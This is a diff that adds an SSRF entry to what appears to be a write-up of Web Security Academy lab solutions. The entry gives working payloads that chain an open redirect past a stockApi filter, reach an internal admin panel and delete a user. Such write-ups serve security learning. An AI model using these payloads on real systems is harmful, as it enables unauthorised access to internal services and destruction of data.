@@ -306,3 +306,23 @@ https://YOUR-LAB-ID.web-security-academy.net/oauth-callback?code=STOLEN-CODE
 ```
 
 ---
+
+## SSRF
+
+### SSRF with filter bypass via open redirection vulnerability
+
+**Methodology:** The `stockApi` parameter can't reach internal hosts directly (filtered), but the `path` parameter in `/product/nextProduct` is an open redirect. Point `stockApi` at that open redirect to bounce the server-side request to the internal admin interface.
+
+**Payload(s):**
+
+Reach admin via open redirect:
+```
+/product/nextProduct?path=http://192.168.0.12:8080/admin
+```
+
+Delete carlos:
+```
+/product/nextProduct?path=http://192.168.0.12:8080/admin/delete?username=carlos
+```
+
+---
